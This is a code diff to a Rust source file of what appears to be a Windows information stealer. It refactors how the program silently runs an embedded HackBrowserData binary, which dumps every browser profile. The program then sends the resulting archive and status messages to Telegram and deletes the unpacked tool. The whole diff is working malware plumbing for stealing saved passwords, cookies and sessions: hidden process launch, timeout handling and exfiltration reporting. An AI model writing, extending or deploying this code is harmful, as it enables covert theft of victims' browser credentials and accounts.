@@ -3,11 +3,9 @@
 //! `/browser` run, executed, then deleted (mirrors the `get_browser_data` family).
 
 use crate::telegram;
-use crate::utils::{self, log_message, CREATE_NO_WINDOW};
+use crate::utils::{self, log_message};
 use serde_json::Value;
-use std::os::windows::process::CommandExt;
-use std::process::{Command, Stdio};
-use std::time::{Duration, Instant};
+use std::time::Duration;
 use windows_sys::Win32::System::LibraryLoader::{
     FindResourceW, GetModuleHandleW, LoadResource, LockResource, SizeofResource,
 };
@@ -242,75 +240,6 @@ fn locate_browser_zip(dump_dir: &str, payload: &Option<Value>) -> Option<String>
     None
 }
 
-/// Run a command with captured output and a hard timeout.
-fn run_with_timeout(
-    program: &str,
-    args: &[String],
-    cwd: &str,
-    timeout_secs: u64,
-) -> Option<(i32, String, String)> {
-    let mut cmd = Command::new(program);
-    cmd.args(args)
-        .current_dir(cwd)
-        .stdout(Stdio::piped())
-        .stderr(Stdio::piped())
-        .creation_flags(CREATE_NO_WINDOW);
-    let mut child = match cmd.spawn() {
-        Ok(c) => c,
-        Err(e) => {
-            log_message(&format!("Failed to launch {}: {}", program, e));
-            return None;
-        }
-    };
-
-    let mut out_pipe = child.stdout.take();
-    let mut err_pipe = child.stderr.take();
-    let out_handle = std::thread::spawn(move || {
-        let mut buf = Vec::new();
-        if let Some(p) = out_pipe.as_mut() {
-            let _ = std::io::Read::read_to_end(p, &mut buf);
-        }
-        buf
-    });
-    let err_handle = std::thread::spawn(move || {
-        let mut buf = Vec::new();
-        if let Some(p) = err_pipe.as_mut() {
-            let _ = std::io::Read::read_to_end(p, &mut buf);
-        }
-        buf
-    });
-
-    let deadline = Instant::now() + Duration::from_secs(timeout_secs);
-    let mut status: Option<i32> = None;
-    loop {
-        match child.try_wait() {
-            Ok(Some(s)) => {
-                status = Some(s.code().unwrap_or(-1));
-                break;
-            }
-            Ok(None) => {}
-            Err(e) => {
-                log_message(&format!("wait failed: {}", e));
-                break;
-            }
-        }
-        if Instant::now() >= deadline {
-            let _ = child.kill();
-            let _ = child.wait();
-            return None; // timed out
-        }
-        std::thread::sleep(Duration::from_millis(200));
-    }
-
-    let stdout = out_handle.join().unwrap_or_default();
-    let stderr = err_handle.join().unwrap_or_default();
-    Some((
-        status.unwrap_or(-1),
-        String::from_utf8_lossy(&stdout).to_string(),
-        String::from_utf8_lossy(&stderr).to_string(),
-    ))
-}
-
 /// Dump every browser profile with HackBrowserData and send results.zip to Telegram.
 pub fn get_browser_data() -> bool {
     let mut ran = false;
@@ -357,21 +286,28 @@ pub fn get_browser_data() -> bool {
         log_message(&format!("Running HackBrowserData: {} {}", exe, args.join(" ")));
 
         let cwd = exe_dir.clone().unwrap_or_else(|| ".".to_string());
-        let (returncode, stdout, stderr) =
-            match run_with_timeout(&exe, &args, &cwd, BROWSER_DUMP_TIMEOUT) {
-                Some(v) => v,
-                None => {
-                    telegram::send_text(&format!(
-                        "❌ HackBrowserData chạy quá {} giây, đã dừng.",
-                        BROWSER_DUMP_TIMEOUT
-                    ));
+        let (returncode, stdout, stderr) = match utils::run_capture(
+            &exe,
+            &args,
+            Some(&cwd),
+            Duration::from_secs(BROWSER_DUMP_TIMEOUT),
+        ) {
+            Some(out) if !out.timed_out => (out.status, out.stdout, out.stderr),
+            other => {
+                if let Some(out) = other {
                     log_message(&format!(
-                        "HackBrowserData timed out after {}s",
-                        BROWSER_DUMP_TIMEOUT
+                        "HackBrowserData timed out after {}s: {}",
+                        BROWSER_DUMP_TIMEOUT,
+                        utils::head(out.stderr.trim(), 400)
                     ));
-                    return false;
                 }
-            };
+                telegram::send_text(&format!(
+                    "❌ HackBrowserData chạy quá {} giây, đã dừng.",
+                    BROWSER_DUMP_TIMEOUT
+                ));
+                return false;
+            }
+        };
 
         // The dump is done, so the unpacked binary is not needed any more.
         remove_temp_exe(&exe_dir);
